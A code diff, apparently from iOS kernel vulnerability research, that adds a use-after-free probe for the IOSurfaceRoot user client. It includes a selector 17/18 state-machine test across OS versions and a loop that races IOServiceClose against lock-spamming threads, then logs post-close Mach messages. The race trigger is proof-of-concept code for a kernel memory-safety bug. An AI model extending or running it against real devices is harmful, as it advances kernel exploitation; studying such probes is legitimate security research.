@@ -224,6 +224,133 @@ static void *lockSpam(void *arg) {
     return NULL;
 }
 
+// Receive up to max_msgs notification messages from the wake port.
+// Returns the number of messages received; fills `first` with the first 4 words.
+static int drainPort(mach_port_t wp, int timeout_ms, uint64_t *first, int max_msgs) {
+    uint8_t buf[512];
+    int n = 0;
+    if (first) first[0] = first[1] = first[2] = first[3] = 0;
+    while (n < max_msgs) {
+        memset(buf, 0, sizeof(buf));
+        mach_msg_header_t *h = (mach_msg_header_t *)buf;
+        mach_msg_return_t mr = mach_msg(h, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0,
+                                        (mach_msg_size_t)sizeof(buf), wp,
+                                        (mach_msg_timeout_t)timeout_ms, MACH_PORT_NULL);
+        if (mr != MACH_MSG_SUCCESS) {
+            if (mr == MACH_RCV_TOO_LARGE) {
+                ULog(@"wake port: MACH_RCV_TOO_LARGE (msg size %u)", h->msgh_size);
+            }
+            break;
+        }
+        if (n == 0 && first) {
+            memcpy(first, buf, 32);
+        }
+        n++;
+        timeout_ms = 0;  // drain the rest without blocking
+    }
+    return n;
+}
+
+// 27.0.1 state machine: 17 (register) -> 17 (dup) -> 18 (deregister) -> 17
+// (re-register). On 27.2 step 4 returns kIOReturnNotAttached (0xE00002D8);
+// on 27.0.1 it returns SUCCESS (missing sticky flag).
+static void stateMachineTest(void) {
+    io_connect_t c = 0;
+    mach_port_t wp = newWakePort();
+    if (openSurfaceRoot(&c) != KERN_SUCCESS) {
+        ULog(@"state: open failed");
+        dropPort(wp);
+        return;
+    }
+    kern_return_t r1 = callSel17(c, 1, wp);
+    kern_return_t r2 = callSel17(c, 1, wp);
+    kern_return_t r3 = IOConnectCallMethod(c, 18, NULL, 0, (uint64_t[]){1, 2, 3}, 24,
+                                           NULL, NULL, NULL, NULL);
+    kern_return_t r4 = callSel17(c, 1, wp);
+    ULog(@"state 17=%#x %s | 17dup=%#x %s | 18=%#x %s | 17again=%#x %s",
+         (uint32_t)r1, rcName((uint32_t)r1),
+         (uint32_t)r2, rcName((uint32_t)r2),
+         (uint32_t)r3, rcName((uint32_t)r3),
+         (uint32_t)r4, rcName((uint32_t)r4));
+    uafBreadcrumb([NSString stringWithFormat:
+                   @"state 17=%#x 17dup=%#x 18=%#x 17again=%#x",
+                   (uint32_t)r1, (uint32_t)r2, (uint32_t)r3, (uint32_t)r4]);
+    IOServiceClose(c);
+    dropPort(wp);
+}
+
+// Silent-UAF detector for no-MTE devices.
+// A live async registration owns a send right to the wake port. On a clean
+// teardown that reference is released, so no message can arrive after
+// IOServiceClose. If the teardown race leaves a stale registry node, the
+// kernel's notify delivery keeps signalling the old port -> post-close
+// messages. This is observable without MTE and without panicking.
+static int runDetect(int shape, int iters) {
+    int anomalies = 0;
+    for (int iter = 0; iter < iters; iter++) {
+        io_connect_t c = 0;
+        mach_port_t wp = newWakePort();
+        if (openSurfaceRoot(&c) != KERN_SUCCESS) {
+            ULog(@"detect %d: open failed", iter);
+            dropPort(wp);
+            return -2;
+        }
+        kern_return_t r = callSel17(c, shape, wp);
+        if (r != KERN_SUCCESS) {
+            ULog(@"detect %d: sel17 -> 0x%x %s", iter, (uint32_t)r, rcName((uint32_t)r));
+            IOServiceClose(c);
+            dropPort(wp);
+            return -3;
+        }
+        IOSurfaceRefC s = mkSurface();
+        if (!s) {
+            ULog(@"detect %d: IOSurfaceCreate failed", iter);
+            IOServiceClose(c);
+            dropPort(wp);
+            return -4;
+        }
+
+        pthread_t th[4];
+        int nthreads = 0;
+        gRun = 1;
+        for (int i = 0; i < 4; i++) {
+            if (pthread_create(&th[nthreads], NULL, lockSpam, s) == 0) nthreads++;
+        }
+
+        int delay = 200 + (iter % 40) * 25;
+        usleep(delay);
+
+        uint64_t preFirst[4] = {0};
+        int pre = drainPort(wp, 0, preFirst, 32);
+
+        uafBreadcrumb([NSString stringWithFormat:
+                       @"detect %d begin (delay %d premsgs %d)", iter, delay, pre]);
+        IOServiceClose(c);
+
+        usleep(300);
+        uint64_t postFirst[4] = {0};
+        int post = drainPort(wp, 1, postFirst, 32);
+
+        gRun = 0;
+        for (int i = 0; i < nthreads; i++) pthread_join(th[i], NULL);
+        CFRelease(s);
+        dropPort(wp);
+
+        uafBreadcrumb([NSString stringWithFormat:@"detect %d end postmsgs %d", iter, post]);
+        if (post > 0) {
+            anomalies++;
+            ULog(@"ANOMALY iter %d: post-close messages=%d words=%#llx %#llx %#llx %#llx (pre=%d)",
+                 iter, post,
+                 (unsigned long long)postFirst[0], (unsigned long long)postFirst[1],
+                 (unsigned long long)postFirst[2], (unsigned long long)postFirst[3], pre);
+        } else if ((iter % 20) == 0) {
+            ULog(@"detect %d: pre=%d post=0", iter, pre);
+        }
+    }
+    ULog(@"detect done: iterations=%d anomalies=%d", iters, anomalies);
+    return anomalies > 0 ? anomalies : 0;
+}
+
 static int runLockdeg(int shape, int iters, int useThreads) {
     for (int iter = 0; iter < iters; iter++) {
         io_connect_t c = 0;
@@ -292,6 +419,18 @@ int run_uaf_probe(int mode) {
         if (mode == 0) {
             int shape = calibrate();
             rc = shape >= 0 ? shape : -1;
+        } else if (mode == 3) {
+            // deterministic state-machine check + silent-UAF detector
+            stateMachineTest();
+            int shape = calibrate();
+            if (shape < 0) {
+                ULog(@"no working selector 17 shape; abort detect");
+                rc = -10;
+            } else {
+                uafBreadcrumb(@"detect loop start");
+                rc = runDetect(shape, 200);
+                uafBreadcrumb(@"detect loop end");
+            }
         } else {
             int shape = calibrate();
             if (shape < 0) {
